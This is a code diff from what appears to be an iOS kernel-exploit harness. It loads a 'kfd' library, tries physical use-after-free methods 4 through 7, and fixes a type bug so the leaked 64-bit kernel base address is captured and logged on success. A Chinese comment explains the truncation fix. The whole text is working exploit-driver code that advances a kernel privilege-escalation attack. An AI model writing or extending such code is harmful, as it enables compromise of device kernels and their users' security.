@@ -1361,15 +1361,17 @@ int sbx_kfd_sweep(void)
     void *h = dlopen(fw.fileSystemRepresentation, RTLD_LAZY);
     sbx_log(@"sweep: kfd=%p", h);
     if (!h) return -1;
-    int (*kinit)(uint64_t, uint64_t, uint64_t, uint64_t) =
-        (int (*)(uint64_t, uint64_t, uint64_t, uint64_t))dlsym(h, "kfd_init");
+    // kfd_init 返回 64 位内核基址，用 int 接会截断（Step96 看到 0x05AF0000 这类
+    // 页对齐大数就是截断后的低 32 位）。
+    uint64_t (*kinit)(uint64_t, uint64_t, uint64_t, uint64_t) =
+        (uint64_t (*)(uint64_t, uint64_t, uint64_t, uint64_t))dlsym(h, "kfd_init");
     sbx_log(@"sweep: kfd_init=%p", (void *)kinit);
     if (!kinit) return -2;
     for (int t = 4; t <= 7; t++) {
         sbx_log(@"sweep: trying puaf=%d", t);
-        int r = kinit((uint64_t)t, 0, 1, 1);
-        sbx_log(@"sweep: puaf=%d -> %d", t, r);
-        if (r == 0) return t;
+        uint64_t r = kinit((uint64_t)t, 0, 1, 1);
+        sbx_log(@"sweep: puaf=%d -> kbase=%#llx", t, (unsigned long long)r);
+        if (r != 0) { sbx_log(@"sweep: SUCCESS puaf=%d kbase=%#llx", t, (unsigned long long)r); return t; }
     }
     return 0;
 }
